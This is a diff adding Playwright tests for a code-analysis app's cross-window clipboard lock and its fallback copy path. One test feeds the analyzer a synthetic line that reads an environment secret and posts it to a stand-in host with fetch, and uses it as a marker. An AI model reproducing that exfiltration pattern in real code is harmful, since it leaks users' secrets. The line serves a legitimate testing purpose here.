@@ -3974,3 +3974,64 @@ test("native offline paste preserves selected draft when resulting UTF-8 source 
     assert.equal(await page.inputValue("#source"),"export const valid = 2;");
   } finally {await context.close();}
 });
+
+test("same-origin Chromium clipboard lock refuses concurrent writes from another window", async () => {
+  const context = await browser.newContext({viewport:{width:360,height:800},hasTouch:true,permissions:["clipboard-read","clipboard-write"]});
+  try {
+    const first = await context.newPage(), second = await context.newPage();
+    await first.goto(appUrl); await first.waitForSelector('#offline-status[data-cache="ready"]');
+    await second.goto(appUrl); await second.waitForSelector('#offline-status[data-cache="ready"]');
+    await context.setOffline(true);
+    await first.reload(); await first.waitForSelector('#result-panel[data-state="done"]');
+    await second.reload(); await second.waitForSelector('#result-panel[data-state="done"]');
+    assert.equal(await first.evaluate(()=>!!navigator.locks),true);
+    const marker = "SYNTHETIC_PRIVATE_CROSS_WINDOW";
+    await first.bringToFront();
+    await first.fill("#source","const t = process.env."+marker+"; fetch('https://example.invalid',{body:t});");
+    await first.tap("#analyze-button"); await first.waitForSelector('#result-panel[data-state="done"]');
+    await first.tap("#tab-button-ir");
+    assert.match(await first.textContent("#ir-output"),new RegExp(marker));
+    await second.bringToFront();
+    await second.locator("#archive-input").setInputFiles({name:"synthetic.zip",mimeType:"application/zip",buffer:makeZip([{name:"SYNTHETIC_PRIVATE_PATH/source.js",content:"const x=1;"}])});
+    await second.waitForSelector('#archive-panel[data-scan="finished"]');
+    // Defer one real API call behind a controlled async boundary.
+    // The lock must stay held across windows until that write settles.
+    await first.bringToFront();
+    await first.evaluate(()=>{
+      const real=navigator.clipboard.writeText.bind(navigator.clipboard);
+      Object.defineProperty(navigator,"clipboard",{configurable:true,value:{writeText:text=>new Promise((resolve,reject)=>{
+        window.releaseTestClipboard=()=>real(text).then(resolve,reject);
+      })}});
+    });
+    await first.tap("#copy-ir");
+    await first.waitForFunction(()=>typeof window.releaseTestClipboard==="function");
+    await second.bringToFront();
+    await second.tap("#archive-copy-agent");
+    await second.waitForFunction(()=>document.querySelector("#archive-report-status").textContent.includes("Another copy is still pending"));
+    await first.bringToFront();
+    await first.evaluate(()=>window.releaseTestClipboard());
+    await first.waitForFunction(()=>!document.getElementById("copy-ir").disabled);
+    await first.evaluate(()=>delete navigator.clipboard);
+    await second.bringToFront();
+    await second.tap("#archive-copy-agent");
+    await second.waitForFunction(()=>document.querySelector("#archive-report-status").textContent.includes("Path-free agent summary copied"));
+    const safeText=await second.evaluate(()=>navigator.clipboard.readText());
+    assert.doesNotMatch(safeText,/SYNTHETIC_PRIVATE/);
+    const safe=JSON.parse(safeText);
+    assert.equal(typeof safe.analysisId,"string");
+    assert.equal(typeof safe.revision,"number");
+    assert.equal(await first.inputValue("#source"),"const t = process.env."+marker+"; fetch('https://example.invalid',{body:t});");
+  } finally {await context.close();}
+});
+
+test("clipboard direct gesture fallback works when cross-window locking is unavailable", async () => {
+  const context = await browser.newContext({permissions:["clipboard-read","clipboard-write"]});
+  try {
+    const page = await context.newPage();
+    await page.goto(appUrl); await page.waitForSelector('#result-panel[data-state="done"]');
+    await page.evaluate(()=>Object.defineProperty(navigator,"locks",{configurable:true,value:undefined}));
+    await page.locator("#copy-mcp-command").click();
+    await page.waitForFunction(()=>document.getElementById("copy-mcp-command").textContent==="Copied");
+    assert.equal(await page.evaluate(()=>navigator.clipboard.readText()),"npx -y sentinel-ir-mcp@stable-0.5 setup");
+  } finally {await context.close();}
+});
